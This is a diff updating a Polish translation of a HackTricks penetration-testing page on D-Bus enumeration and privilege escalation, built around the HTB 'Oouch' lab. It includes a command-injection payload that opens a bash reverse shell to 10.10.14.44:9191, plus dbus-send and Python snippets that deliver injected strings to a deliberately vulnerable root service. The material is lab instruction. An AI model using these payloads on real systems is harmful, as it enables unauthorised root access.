@@ -1,20 +1,20 @@
-# Enumeracja D-Bus i eskalacja uprawnień przez command injection
+# <span class="translation-source-anchor" id="d-bus-enumeration--command-injection-privilege-escalation"></span>Eskalacja uprawnień przez enumerację D-Bus i wstrzyknięcie poleceń
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## **Enumeracja GUI**
+## <span class="translation-source-anchor" id="gui-enumeration"></span>**Enumeracja w GUI**
 
-D-Bus pełni funkcję mediatora komunikacji międzyprocesowej (IPC) w środowiskach graficznych Ubuntu. W Ubuntu działa jednocześnie kilka magistral komunikatów: magistrala systemowa, wykorzystywana głównie przez **uprzywilejowane usługi do udostępniania usług istotnych dla całego systemu**, oraz magistrala sesji dla każdego zalogowanego użytkownika, udostępniająca usługi istotne wyłącznie dla tego użytkownika. Skupiamy się przede wszystkim na magistrali systemowej ze względu na jej powiązanie z usługami działającymi z wyższymi uprawnieniami (np. jako root), ponieważ naszym celem jest eskalacja uprawnień. Architektura D-Bus wykorzystuje „router” dla każdej magistrali sesji, który przekierowuje komunikaty klientów do odpowiednich usług na podstawie adresu podanego przez klientów dla usługi, z którą chcą się komunikować.<sup>[[1]](#references)</sup>
+D-Bus pełni rolę pośrednika komunikacji międzyprocesowej (IPC) w środowiskach graficznych Ubuntu. W Ubuntu działa jednocześnie kilka magistral komunikatów: magistrala systemowa, używana głównie przez **usługi z podwyższonymi uprawnieniami do udostępniania usług istotnych dla całego systemu**, oraz magistrala sesji dla każdego zalogowanego użytkownika, udostępniająca usługi istotne wyłącznie dla danego użytkownika. Skupiamy się przede wszystkim na magistrali systemowej, ponieważ jest powiązana z usługami działającymi z wyższymi uprawnieniami (np. roota), a naszym celem jest eskalacja uprawnień. Warto zauważyć, że architektura D-Bus wykorzystuje „router” dla każdej magistrali sesji. Odpowiada on za przekierowywanie komunikatów klientów do odpowiednich usług na podstawie adresu określonego przez klientów dla usługi, z którą chcą się komunikować.<sup>[[1]](#references)</sup>
 
-Usługi w D-Bus są definiowane przez udostępniane przez nie **obiekty** i **interfejsy**. Obiekty można porównać do instancji klas w standardowych językach OOP; każda instancja jest jednoznacznie identyfikowana przez **ścieżkę obiektu**. Ta ścieżka, podobnie jak ścieżka w systemie plików, jednoznacznie identyfikuje każdy obiekt udostępniany przez usługę. Ważnym z punktu widzenia analizy interfejsem jest **org.freedesktop.DBus.Introspectable**, który zawiera jedną metodę: Introspect. Metoda ta zwraca reprezentację XML obsługiwanych przez obiekt metod, sygnałów i właściwości. Skupiamy się tu na metodach, pomijając właściwości i sygnały.
+Usługi w D-Bus są definiowane przez udostępniane przez nie **obiekty** i **interfejsy** . Obiekty można porównać do instancji klas w standardowych językach obiektowych (OOP); każda instancja jest jednoznacznie identyfikowana przez **ścieżkę obiektu**. Ta ścieżka, podobnie jak ścieżka systemu plików, jednoznacznie identyfikuje każdy obiekt udostępniany przez usługę. Kluczowym interfejsem w kontekście badań jest interfejs **org.freedesktop.DBus.Introspectable** , który zawiera jedną metodę: Introspect. Metoda ta zwraca reprezentację XML obsługiwanych przez obiekt metod, sygnałów i właściwości; tutaj skupiamy się na metodach, pomijając właściwości i sygnały.
 
-Do komunikacji z interfejsem D-Bus użyto dwóch narzędzi: narzędzia CLI o nazwie **gdbus**, które ułatwia wywoływanie w skryptach metod udostępnianych przez D-Bus, oraz [**D-Feet**](https://wiki.gnome.org/Apps/DFeet) — narzędzia GUI opartego na Pythonie, zaprojektowanego do enumerowania usług dostępnych na każdej magistrali i wyświetlania obiektów zawartych w każdej usłudze.
+Do komunikacji z interfejsem D-Bus użyto dwóch narzędzi: narzędzia CLI o nazwie **gdbus** , które ułatwia wywoływanie w skryptach metod udostępnianych przez D-Bus, oraz [**D-Feet**](https://wiki.gnome.org/Apps/DFeet), narzędzia graficznego opartego na Pythonie, przeznaczonego do enumerowania usług dostępnych na każdej magistrali i wyświetlania obiektów zawartych w każdej usłudze.
 
 ```bash
 sudo apt-get install d-feet
 ```
 
-Jeśli sprawdzasz **session bus**, najpierw potwierdź aktualny adres:
+Jeśli sprawdzasz **magistralę sesji**, najpierw potwierdź jej bieżący adres:
 
 ```bash
 echo "$DBUS_SESSION_BUS_ADDRESS"
@@ -24,21 +24,21 @@ echo "$DBUS_SESSION_BUS_ADDRESS"
 
 ![https://unit42.paloaltonetworks.com/wp-content/uploads/2019/07/word-image-22.png](https://unit42.paloaltonetworks.com/wp-content/uploads/2019/07/word-image-22.png)
 
-Na pierwszym obrazie pokazano usługi zarejestrowane w systemowej magistrali D-Bus; **org.debin.apt** jest wyróżniona po wybraniu przycisku System Bus. D-Feet odpytuje tę usługę o obiekty, a następnie wyświetla interfejsy, metody, właściwości i sygnały wybranych obiektów, co widać na drugim obrazie. Szczegółowo opisano też sygnaturę każdej metody.
+Na pierwszym obrazie przedstawiono usługi zarejestrowane na magistrali systemowej D-Bus; po wybraniu przycisku System Bus wyróżniono usługę **org.debin.apt** . D-Feet odpytuje tę usługę o obiekty, a następnie wyświetla interfejsy, metody, właściwości i sygnały wybranych obiektów, co pokazano na drugim obrazie. Podano również sygnaturę każdej metody.
 
-Przydatną funkcją jest wyświetlanie **identyfikatora procesu (pid)** i **wiersza poleceń** usługi, co pozwala sprawdzić, czy działa ona z podwyższonymi uprawnieniami — istotna kwestia z punktu widzenia badań.
+Istotną funkcją jest wyświetlanie **identyfikatora procesu (pid)** usługi oraz jej **wiersza poleceń**, co przydaje się do sprawdzenia, czy usługa działa z podwyższonymi uprawnieniami — istotne z punktu widzenia badań.
 
-**D-Feet pozwala również wywoływać metody**: użytkownicy mogą podawać wyrażenia Pythona jako parametry, które D-Feet konwertuje na typy D-Bus przed przekazaniem ich do usługi.
+**D-Feet umożliwia również wywoływanie metod**: użytkownicy mogą wprowadzać wyrażenia Pythona jako parametry, które D-Feet konwertuje na typy D-Bus przed przekazaniem ich usłudze.
 
-Należy jednak pamiętać, że **niektóre metody wymagają uwierzytelnienia**, zanim będzie można je wywołać. Pominiemy je, ponieważ naszym celem jest podniesienie uprawnień bez danych uwierzytelniających.
+Należy jednak pamiętać, że **niektóre metody wymagają uwierzytelnienia** , zanim będzie można je wywołać. Pominiemy te metody, ponieważ naszym celem jest eskalacja uprawnień bez poświadczeń.
 
-Warto też zauważyć, że niektóre usługi pytają inną usługę D-Bus o nazwie org.freedeskto.PolicyKit1, czy użytkownik powinien mieć możliwość wykonania określonych działań.
+Warto również pamiętać, że niektóre usługi pytają inną usługę D-Bus o nazwie org.freedeskto.PolicyKit1, czy użytkownik powinien mieć możliwość wykonania określonych działań.
 
-## **Enumeracja z wiersza poleceń**
+## <span class="translation-source-anchor" id="cmd-line-enumeration"></span>**Enumeracja z wiersza poleceń**
 
-### Wyświetlanie obiektów usługi
+### <span class="translation-source-anchor" id="list-service-objects"></span>Wyświetlanie obiektów usługi
 
-Można wyświetlić otwarte interfejsy D-Bus za pomocą:
+Otwarte interfejsy D-Bus można wyświetlić za pomocą:
 
 ```bash
 busctl list #List D-Bus interfaces
@@ -64,22 +64,22 @@ org.freedesktop.hostname1                - -               -                (act
 org.freedesktop.locale1                  - -               -                (activatable) -                         -
 ```
 
-Usługi oznaczone jako **`(activatable)`** są szczególnie interesujące, ponieważ **jeszcze nie działają**, ale żądanie wysłane przez bus może uruchomić je na żądanie. Nie poprzestawaj na `busctl list`; ustal, jakie pliki binarne są uruchamiane dla tych nazw.
+Usługi oznaczone jako **`(activatable)`** są szczególnie interesujące, ponieważ **jeszcze nie działają**, ale żądanie wysłane do magistrali może je uruchomić na żądanie. Nie poprzestawaj na `busctl list`; ustal, jakie rzeczywiste pliki binarne są przypisane do tych nazw.
 
 ```bash
 ls -la /usr/share/dbus-1/system-services/ /usr/share/dbus-1/services/ 2>/dev/null
 grep -RInE '^(Name|Exec|User)=' /usr/share/dbus-1/system-services /usr/share/dbus-1/services 2>/dev/null
 ```
 
-To szybko pokazuje, która ścieżka `Exec=` zostanie uruchomiona dla aktywowalnej nazwy i z jaką tożsamością. Jeśli plik binarny lub łańcuch jego uruchamiania są słabo zabezpieczone, nieaktywna usługa nadal może stanowić ścieżkę do eskalacji uprawnień.
+Dzięki temu szybko ustalisz, która ścieżka `Exec=` zostanie uruchomiona dla aktywowalnej nazwy i z jaką tożsamością. Jeśli plik binarny lub łańcuch jego uruchamiania jest słabo zabezpieczony, nieaktywna usługa nadal może stanowić ścieżkę eskalacji uprawnień.
 
-W przypadku uprzywilejowanej usługi do tworzenia obrazów USB powiąż jej nazwę na system busie z **efektywną** polityką dotyczącą akcji zapisu obrazu. Starsza reguła dostawcy może przyznawać administracyjnej grupie Unix `ResultActive=yes` bez żądania hasła; sprawdź, czy bieżące konto należy do tej grupy, sesja jest aktywna, reguła jest faktycznie załadowana i nie została nadpisana, a zainstalowany helper nadal akceptuje wybrane przez wywołującego ścieżki źródłowe i docelowe. Sam deskryptor usługi lub stara wersja pakietu nie dowodzą, że możliwy jest dostęp do dowolnych plików. Brak deskryptora aktywacji nie wyklucza też działającej już usługi. Sprawdź niezmienne pliki polityki i usługi, nie wywołując metody zapisu obrazu; zobacz [oryginalną analizę usługi](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/).
+W przypadku uprzywilejowanej usługi do obrazowania USB powiąż jej nazwę w magistrali systemowej z **obowiązującą** polityką dotyczącą zapisu obrazu. Starsza reguła dostawcy może przyznawać administracyjnej grupie uniksowej `ResultActive=yes` bez wyświetlania monitu o hasło; potwierdź, że bieżące konto należy do tej grupy, sesja jest aktywna, reguła jest rzeczywiście załadowana i nie została nadpisana, a zainstalowane narzędzie pomocnicze nadal akceptuje wskazane przez wywołującego ścieżki źródłowe i docelowe. Sam opis usługi ani stara wersja pakietu nie dowodzą, że możliwy jest dostęp do dowolnych plików. Brak deskryptora aktywacji nie wyklucza też, że usługa już działa. Sprawdź stałe pliki polityk i usług bez wywoływania metody zapisu obrazu; zobacz [oryginalną analizę usługi](https://unit42.paloaltonetworks.com/usbcreator-d-bus-privilege-escalation-in-ubuntu-desktop/).
 
-#### Połączenia
+#### <span class="translation-source-anchor" id="connections"></span>Połączenia
 
-[Z Wikipedii:](https://en.wikipedia.org/wiki/D-Bus) Gdy proces nawiązuje połączenie z bus, bus przypisuje temu połączeniu specjalną nazwę busa, zwaną _unikalną nazwą połączenia_. Nazwy busa tego typu są niezmienne — gwarantuje się, że nie ulegną zmianie, dopóki istnieje połączenie — i, co ważniejsze, nie można ich ponownie użyć przez cały czas działania busa. Oznacza to, że żadne inne połączenie z tym busem nigdy nie otrzyma takiej unikalnej nazwy połączenia, nawet jeśli ten sam proces zamknie połączenie z busem i utworzy nowe. Unikalne nazwy połączeń można łatwo rozpoznać, ponieważ zaczynają się od dwukropka — znaku, którego poza tym nie wolno używać.<sup>[[4]](#references)</sup>
+[Z Wikipedii:](https://en.wikipedia.org/wiki/D-Bus) Gdy proces nawiązuje połączenie z magistralą, magistrala przypisuje mu specjalną nazwę, zwaną _unikatową nazwą połączenia_. Nazwy magistrali tego typu są niezmienne — gwarantuje się, że nie ulegną zmianie, dopóki istnieje połączenie — a co ważniejsze, nie można ich ponownie wykorzystać w trakcie działania magistrali. Oznacza to, że żadne inne połączenie z tą magistralą nigdy nie otrzyma takiej unikatowej nazwy połączenia, nawet jeśli ten sam proces zamknie połączenie z magistralą i utworzy nowe. Unikatowe nazwy połączeń łatwo rozpoznać, ponieważ zaczynają się od znaku dwukropka, który w innych przypadkach jest niedozwolony.<sup>[[4]](#references)</sup>
 
-### Informacje o obiekcie usługi
+### <span class="translation-source-anchor" id="service-object-info"></span>Informacje o obiekcie usługi
 
 Następnie możesz uzyskać informacje o interfejsie za pomocą:
 
@@ -143,7 +143,7 @@ BoundingCapabilities=cap_chown cap_dac_override cap_dac_read_search
         cap_wake_alarm cap_block_suspend cap_audit_read
 ```
 
-Powiąż także nazwę magistrali z odpowiadającą jej jednostką `systemd` i ścieżką pliku wykonywalnego:
+Powiąż też nazwę magistrali z jednostką `systemd` i ścieżką do pliku wykonywalnego:
 
 ```bash
 systemctl status dbus-server.service --no-pager
@@ -151,11 +151,11 @@ systemctl cat dbus-server.service
 namei -l /root/dbus-server
 ```
 
-To odpowiada na istotne podczas privesc pytanie operacyjne: **jeśli wywołanie metody się powiedzie, który rzeczywisty plik binarny i która jednostka wykonają działanie?**
+To odpowiada na istotne podczas eskalacji uprawnień pytanie operacyjne: **jeśli wywołanie metody się powiedzie, który rzeczywisty plik binarny i która jednostka wykonają działanie?**
 
-### Wyświetlanie interfejsów obiektu usługi
+### <span class="translation-source-anchor" id="list-interfaces-of-a-service-object"></span>Wyświetlanie interfejsów obiektu usługi
 
-Musisz mieć wystarczające uprawnienia.
+Musisz mieć odpowiednie uprawnienia.
 
 ```bash
 busctl tree htb.oouch.Block #Get Interfaces of the service object
@@ -165,9 +165,9 @@ busctl tree htb.oouch.Block #Get Interfaces of the service object
     └─/htb/oouch/Block
 ```
 
-### Interfejs introspekcji obiektu usługi
+### <span class="translation-source-anchor" id="introspect-interface-of-a-service-object"></span>Introspekcja interfejsu obiektu usługi
 
-Zwróć uwagę, że w tym przykładzie wybrano najnowszy interfejs wykryty za pomocą parametru `tree` (_zobacz poprzednią sekcję_):
+Zwróć uwagę, że w tym przykładzie wybrano najnowszy znaleziony interfejs za pomocą parametru `tree` (_zobacz poprzednią sekcję_):
 
 ```bash
 busctl introspect htb.oouch.Block /htb/oouch/Block #Get methods of the interface
@@ -187,21 +187,21 @@ org.freedesktop.DBus.Properties     interface -         -            -
 .PropertiesChanged                  signal    sa{sv}as  -            -
 ```
 
-Zwróć uwagę na metodę `.Block` interfejsu `htb.oouch.Block` (tę, która nas interesuje). Litera „s” w pozostałych kolumnach może oznaczać, że oczekuje on ciągu znaków.
+Zwróć uwagę na metodę `.Block` interfejsu `htb.oouch.Block` (tę, która nas interesuje). Litera „s” w pozostałych kolumnach może oznaczać, że metoda oczekuje ciągu znaków.
 
-Zanim spróbujesz czegoś niebezpiecznego, najpierw zweryfikuj metodę służącą do odczytu lub inną metodę niskiego ryzyka. Pozwala to łatwo rozróżnić trzy przypadki: nieprawidłową składnię, metodę dostępną, ale zablokowaną, oraz metodę dostępną i dozwoloną.
+Zanim spróbujesz czegoś niebezpiecznego, najpierw sprawdź metodę **nastawioną na odczyt** lub inną metodę o niskim ryzyku. Pozwoli to jasno rozróżnić trzy przypadki: nieprawidłową składnię, dostęp do metody z odmową uprawnień albo dostęp do metody i przyznane uprawnienia.
 
 ```bash
 busctl call org.freedesktop.login1 /org/freedesktop/login1 org.freedesktop.login1.Manager CanReboot
 gdbus call --system --dest org.freedesktop.login1 --object-path /org/freedesktop/login1 --method org.freedesktop.login1.Manager.CanReboot
 ```
 
-### Powiąż metody D-Bus z politykami i działaniami
+### <span class="translation-source-anchor" id="correlate-d-bus-methods-with-policies-and-actions"></span>Powiązywanie metod D-Bus z politykami i działaniami
 
-Introspekcja informuje, **co** możesz wywołać, ale nie wyjaśnia, **dlaczego** wywołanie jest dozwolone lub odrzucone. Aby rzetelnie przeprowadzić analizę privesc, zwykle trzeba sprawdzić jednocześnie **trzy warstwy**:
+Introspekcja informuje, **co** możesz wywołać, ale nie wyjaśnia, **dlaczego** dane wywołanie jest dozwolone lub odrzucane. Do praktycznej analizy eskalacji uprawnień zwykle trzeba sprawdzić jednocześnie **trzy warstwy**:
 
-1. **Metadane aktywacji** (pliki `.service` lub `SystemdService=`), aby ustalić, jaki plik binarny i jednostka zostaną faktycznie uruchomione.
-2. **Politykę XML D-Bus** (`/etc/dbus-1/system.d/`, `/usr/share/dbus-1/system.d/`), aby ustalić, kto może używać `own`, `send_destination` lub `receive_sender`.
+1. **Metadane aktywacji** (pliki `.service` lub `SystemdService=`), aby ustalić, który plik binarny i jednostka zostaną faktycznie uruchomione.
+2. **Zasady D-Bus w formacie XML** (`/etc/dbus-1/system.d/`, `/usr/share/dbus-1/system.d/`), aby ustalić, kto może `own`, `send_destination` lub `receive_sender`.
 3. **Pliki akcji Polkit** (`/usr/share/polkit-1/actions/*.policy`), aby poznać domyślny model autoryzacji (`allow_active`, `allow_inactive`, `auth_admin`, `auth_self`, `org.freedesktop.policykit.imply`).
 
 Przydatne polecenia:
@@ -213,19 +213,19 @@ grep -RInE 'allow_active|allow_inactive|auth_admin|auth_self|org\.freedesktop\.p
 pkaction --verbose
 ```
 
-Nie zakładaj mapowania 1:1 między metodą D-Bus a akcją Polkit. Ta sama metoda może wybrać inną akcję w zależności od modyfikowanego obiektu lub kontekstu runtime. Dlatego praktyczny workflow wygląda następująco:
+**Nie** zakładaj mapowania 1:1 między metodą D-Bus a akcją Polkit. Ta sama metoda może wybierać inną akcję w zależności od modyfikowanego obiektu lub kontekstu działania. Dlatego praktyczny sposób postępowania wygląda tak:
 
 1. `busctl introspect` / `gdbus introspect`
-2. `pkaction --verbose` i przeszukanie odpowiednich plików `.policy`
-3. Niskiego ryzyka sondowanie na żywo za pomocą `busctl call`, `gdbus call` lub `dbusmap --enable-probes --null-agent`
+2. `pkaction --verbose` oraz wyszukiwanie odpowiednich plików `.policy`
+3. niskiego ryzyka sondy działającego systemu za pomocą `busctl call`, `gdbus call` lub `dbusmap --enable-probes --null-agent`
 
-Usługi proxy lub kompatybilności wymagają szczególnej uwagi. **Proxy działające jako root**, które przekazuje żądania do innej usługi D-Bus za pośrednictwem własnego, wcześniej ustanowionego połączenia, może nieumyślnie sprawić, że backend będzie traktować każde żądanie jako pochodzące od UID 0, o ile tożsamość pierwotnego wywołującego nie zostanie ponownie zweryfikowana.<sup>[[3]](#references)</sup>
+Usługi pośredniczące lub zapewniające zgodność wymagają szczególnej uwagi. **Usługa pośrednicząca działająca jako root** , która przekazuje żądania do innej usługi D-Bus za pośrednictwem własnego, wcześniej ustanowionego połączenia, może nieumyślnie sprawić, że usługa zaplecza będzie traktować każde żądanie jako pochodzące od UID 0, o ile tożsamość pierwotnego wywołującego nie zostanie ponownie zweryfikowana.<sup>[[3]](#references)</sup>
 
-### Interfejs monitorowania/przechwytywania
+### <span class="translation-source-anchor" id="monitorcapture-interface"></span>Interfejs monitorowania/przechwytywania
 
 Mając wystarczające uprawnienia (same uprawnienia `send_destination` i `receive_sender` nie wystarczą), możesz **monitorować komunikację D-Bus**.
 
-Aby **monitorować** **komunikację**, musisz być użytkownikiem **root**. Jeśli mimo to napotkasz problemy, sprawdź [https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/](https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/) oraz [https://wiki.ubuntu.com/DebuggingDBus](https://wiki.ubuntu.com/DebuggingDBus)
+Aby **monitorować** **komunikację** , musisz być **rootem.** Jeśli mimo uprawnień roota nadal napotykasz problemy, sprawdź [https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/](https://piware.de/2013/09/how-to-watch-system-d-bus-method-calls/) oraz [https://wiki.ubuntu.com/DebuggingDBus](https://wiki.ubuntu.com/DebuggingDBus)
 
 > [!WARNING]
 > Jeśli wiesz, jak skonfigurować plik konfiguracyjny D-Bus, aby **umożliwić użytkownikom innym niż root podsłuchiwanie** komunikacji, proszę **skontaktuj się ze mną**!
@@ -238,7 +238,7 @@ sudo busctl monitor #System level, even if this works you will only see messages
 sudo dbus-monitor --system #System level, even if this works you will only see messages you have permissions to see
 ```
 
-W poniższym przykładzie monitorowany jest interfejs `htb.oouch.Block`, a **wiadomość "**_**lalalalal**_**" jest wysyłana wskutek błędnej komunikacji**:
+W poniższym przykładzie monitorowany jest interfejs `htb.oouch.Block`, a **wiadomość „**_**lalalalal**_**” jest wysyłana przez miscommunication**:
 
 ```bash
 busctl monitor htb.oouch.Block
@@ -259,22 +259,22 @@ Monitoring bus message stream.
   };
 ```
 
-Możesz użyć `capture` zamiast `monitor`, aby zapisać wyniki w pliku **pcapng**, który można otworzyć w Wireshark:
+Zamiast `monitor` możesz użyć `capture`, aby zapisać wyniki w pliku **pcapng** , który można otworzyć w Wiresharku:
 
 ```bash
 sudo busctl capture htb.oouch.Block > dbus-htb.oouch.Block.pcapng
 sudo busctl capture > system-bus.pcapng
 ```
 
-#### Filtrowanie całego szumu <a href="#filtering_all_the_noise" id="filtering_all_the_noise"></a>
+#### <span class="translation-source-anchor" id="filtering-all-the-noise"></span>Filtrowanie całego szumu <a href="#filtering_all_the_noise" id="filtering_all_the_noise"></a>
 
-Jeśli na magistrali jest po prostu zbyt dużo informacji, przekaż regułę dopasowania w ten sposób:
+Jeśli na magistrali jest po prostu zbyt dużo informacji, przekaż regułę dopasowania, na przykład taką:
 
 ```bash
 dbus-monitor "type=signal,sender='org.gnome.TypingMonitor',interface='org.gnome.TypingMonitor'"
 ```
 
-Można określić wiele reguł. Jeśli wiadomość pasuje do _którejkolwiek_ z reguł, zostanie wyświetlona. Na przykład:
+Można podać wiele reguł. Wiadomość zostanie wyświetlona, jeśli będzie pasować do _którejkolwiek_ z nich. Na przykład:
 
 ```bash
 dbus-monitor "type=error" "sender=org.freedesktop.SystemToolsBackends"
@@ -284,15 +284,15 @@ dbus-monitor "type=error" "sender=org.freedesktop.SystemToolsBackends"
 dbus-monitor "type=method_call" "type=method_return" "type=error"
 ```
 
-Zobacz [dokumentację D-Bus](http://dbus.freedesktop.org/doc/dbus-specification.html), aby uzyskać więcej informacji o składni reguł dopasowania.<sup>[[7]](#references)</sup>
+Więcej informacji o składni reguł dopasowania znajdziesz w [dokumentacji D-Bus](http://dbus.freedesktop.org/doc/dbus-specification.html).<sup>[[7]](#references)</sup>
 
-### Więcej
+### <span class="translation-source-anchor" id="more"></span>Więcej
 
-`busctl` ma jeszcze więcej opcji, [**znajdziesz je tutaj**](https://www.freedesktop.org/software/systemd/man/busctl.html).
+`busctl` ma jeszcze więcej opcji — [**znajdziesz je wszystkie tutaj**](https://www.freedesktop.org/software/systemd/man/busctl.html).
 
-## **Podatny scenariusz**
+## <span class="translation-source-anchor" id="vulnerable-scenario"></span>**Podatny scenariusz**
 
-Jako użytkownik **qtc na hoście „oouch” z HTB** możesz znaleźć **nieoczekiwany plik konfiguracyjny D-Bus** w lokalizacji _/etc/dbus-1/system.d/htb.oouch.Block.conf_:
+Jako użytkownik **qtc wewnątrz hosta „oouch” z HTB** możesz znaleźć **nieoczekiwany plik konfiguracyjny D-Bus** znajdujący się w _/etc/dbus-1/system.d/htb.oouch.Block.conf_:
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?> <!-- -*- XML -*- -->
@@ -315,9 +315,9 @@ Jako użytkownik **qtc na hoście „oouch” z HTB** możesz znaleźć **nieocz
 </busconfig>
 ```
 
-Z poprzedniej konfiguracji wynika, że **aby wysyłać i odbierać informacje** za pośrednictwem tej komunikacji D-BUS, musisz działać jako użytkownik `root` lub `www-data`.
+Z poprzedniej konfiguracji wynika, że **aby wysyłać i odbierać informacje** za pośrednictwem tej komunikacji D-BUS, musisz być użytkownikiem `root` lub `www-data`.
 
-Jako użytkownik **qtc** w kontenerze dockera **aeb4525789d8** możesz znaleźć kod związany z dbus w pliku _/code/oouch/routes.py._ Oto interesujący fragment:
+Jako użytkownik **qtc** wewnątrz kontenera Docker **aeb4525789d8** możesz znaleźć kod związany z D-Bus w pliku _/code/oouch/routes.py._ Oto interesujący fragment kodu:
 
 ```python
 if primitive_xss.search(form.textfield.data):
@@ -331,14 +331,14 @@ if primitive_xss.search(form.textfield.data):
         return render_template('hacker.html', title='Hacker')
 ```
 
-Jak widać, **łączy się z interfejsem D-Bus** i wysyła do funkcji **„Block”** wartość „client_ip”.
+Jak widać, **nawiązuje on połączenie z interfejsem D-Bus** i przekazuje adres „client_ip” do **funkcji „Block”** .
 
-Po drugiej stronie połączenia D-Bus działa skompilowany binarny program w C. Ten kod **nasłuchuje** połączenia D-Bus **w oczekiwaniu na adres IP i wywołuje iptables za pomocą funkcji `system`**, aby zablokować podany adres IP.\
-**Wywołanie `system` jest celowo podatne na command injection**, więc payload taki jak poniższy utworzy reverse shell: `;bash -c 'bash -i >& /dev/tcp/10.10.14.44/9191 0>&1' #`
+Po drugiej stronie połączenia D-Bus działa skompilowany plik binarny napisany w C. Ten kod **nasłuchuje** w połączeniu D-Bus **na adres IP i wywołuje iptables za pomocą funkcji `system`** , aby zablokować podany adres IP.\
+**Wywołanie funkcji `system` jest celowo podatne na wstrzyknięcie polecenia**, więc taki ładunek utworzy powłokę zwrotną: `;bash -c 'bash -i >& /dev/tcp/10.10.14.44/9191 0>&1' #`
 
-### Wykorzystaj to
+### <span class="translation-source-anchor" id="exploit-it"></span>Wykorzystaj lukę
 
-Na końcu tej strony znajdziesz **pełny kod aplikacji D-Bus w C**. W liniach 91–97 możesz zobaczyć, jak są **rejestrowane `D-Bus object path`** oraz **`interface name`**. Te informacje będą potrzebne do wysłania danych do połączenia D-Bus:
+Na końcu tej strony znajdziesz **pełny kod aplikacji D-Bus w języku C**. W jego treści, w wierszach 91–97, można znaleźć informacje o tym, jak **ścieżka obiektu `D-Bus object path`** oraz **nazwa `interface name`** są **rejestrowane**. Informacje te będą potrzebne do wysłania danych przez połączenie D-Bus:
 
 ```c
         /* Install the object */
@@ -350,7 +350,7 @@ Na końcu tej strony znajdziesz **pełny kod aplikacji D-Bus w C**. W liniach 91
                                      NULL);
 ```
 
-Ponadto w wierszu 57 można zauważyć, że **jedyną metodą zarejestrowaną** dla tej komunikacji D-Bus jest `Block`(_**Dlatego w następnej sekcji payloady będą wysyłane do obiektu usługi `htb.oouch.Block`, interfejsu `/htb/oouch/Block` i metody `Block`**_):
+Ponadto w wierszu 57 można znaleźć informację, że **jedyna zarejestrowana metoda** tej komunikacji D-Bus nazywa się `Block`(_**Dlatego w następnej sekcji ładunki zostaną wysłane do obiektu usługi `htb.oouch.Block`, interfejsu `/htb/oouch/Block` oraz metody `Block`**_):
 
 ```c
 SD_BUS_METHOD("Block", "s", "s", method_block, SD_BUS_VTABLE_UNPRIVILEGED),
@@ -358,7 +358,7 @@ SD_BUS_METHOD("Block", "s", "s", method_block, SD_BUS_VTABLE_UNPRIVILEGED),
 
 #### Python
 
-Poniższy kod w Pythonie wyśle payload do połączenia D-Bus, do metody `Block`, za pomocą `block_iface.Block(runme)` (_zwróć uwagę, że został wyodrębniony z poprzedniego fragmentu kodu_):
+Poniższy kod w Pythonie wyśle ładunek przez połączenie D-Bus do metody `Block` za pomocą `block_iface.Block(runme)` (_zwróć uwagę, że kod został wyodrębniony z poprzedniego fragmentu_):
 
 ```python
 import dbus
@@ -370,22 +370,22 @@ response = block_iface.Block(runme)
 bus.close()
 ```
 
-#### busctl and dbus-send
+#### <span class="translation-source-anchor" id="busctl-and-dbus-send"></span>busctl i dbus-send
 
 ```bash
 dbus-send --system --print-reply --dest=htb.oouch.Block /htb/oouch/Block htb.oouch.Block.Block string:';pring -c 1 10.10.14.44 #'
 ```
 
-- `dbus-send` to narzędzie służące do wysyłania wiadomości do „Message Bus”
-- Message Bus – oprogramowanie używane przez systemy, które ułatwia komunikację między aplikacjami. Jest powiązane z Message Queue (wiadomości są uporządkowane w sekwencji), ale w Message Bus wiadomości są wysyłane w modelu subskrypcji i bardzo szybko.
-- Tag „-system” służy do wskazania, że jest to wiadomość systemowa, a nie sesyjna (domyślnie).
-- Tag „–print-reply” służy do prawidłowego wyświetlenia naszej wiadomości oraz odbierania odpowiedzi w formacie czytelnym dla człowieka.
-- „–dest=Dbus-Interface-Block” Adres interfejsu Dbus.
-- „–string:” – Typ wiadomości, którą chcemy wysłać do interfejsu. Wiadomości można wysyłać w kilku formatach, takich jak double, bytes, booleans, int i objpath. Spośród nich „object path” jest przydatny, gdy chcemy wysłać ścieżkę pliku do interfejsu Dbus. Możemy w tym celu użyć pliku specjalnego (FIFO), aby przekazać polecenie do interfejsu pod postacią nazwy pliku. „string:;” – służy do ponownego wywołania object path, w którym umieszczamy plik/polecenie reverse shell FIFO.
+- `dbus-send` to narzędzie służące do wysyłania wiadomości do „magistrali komunikatów”.
+- Magistrala komunikatów – oprogramowanie używane przez systemy do ułatwiania komunikacji między aplikacjami. Jest powiązana z kolejką komunikatów (wiadomości są uporządkowane w kolejności), ale w magistrali komunikatów są one wysyłane w modelu subskrypcji, a także bardzo szybko.
+- Znacznik „-system” służy do wskazania, że jest to komunikat systemowy, a nie komunikat sesji (domyślnie).
+- Znacznik „–print-reply” służy do odpowiedniego wyświetlenia naszej wiadomości oraz odebrania odpowiedzi w czytelnym dla człowieka formacie.
+- „–dest=Dbus-Interface-Block” to adres interfejsu D-Bus.
+- „–string:” określa typ wiadomości, którą chcemy wysłać do interfejsu. Wiadomości można wysyłać w różnych formatach, takich jak double, bytes, booleans, int czy objpath. Spośród nich „ścieżka obiektu” jest przydatna, gdy chcemy przekazać ścieżkę pliku do interfejsu D-Bus. W tym przypadku możemy użyć specjalnego pliku (FIFO), aby przekazać polecenie do interfejsu w postaci nazwy pliku. „string:;” – służy do ponownego wywołania ścieżki obiektu, w której umieszczamy plik/polecenie powłoki zwrotnej FIFO.
 
-_Należy pamiętać, że w `htb.oouch.Block.Block` pierwsza część (`htb.oouch.Block`) odnosi się do obiektu usługi, a ostatnia (`.Block`) do nazwy metody._
+_Zwróć uwagę, że w `htb.oouch.Block.Block` pierwsza część (`htb.oouch.Block`) wskazuje obiekt usługi, a ostatnia część (`.Block`) wskazuje nazwę metody._
 
-### C code
+### <span class="translation-source-anchor" id="c-code"></span>Kod C
 
 ```c:d-bus_server.c
 //sudo apt install pkgconf
@@ -528,13 +528,13 @@ finish:
 }
 ```
 
-## Zautomatyzowane narzędzia pomocnicze do enumeracji (2023–2025)
+## <span class="translation-source-anchor" id="automated-enumeration-helpers-2023-2025"></span>Zautomatyzowane narzędzia pomocnicze do enumeracji (2023–2025)
 
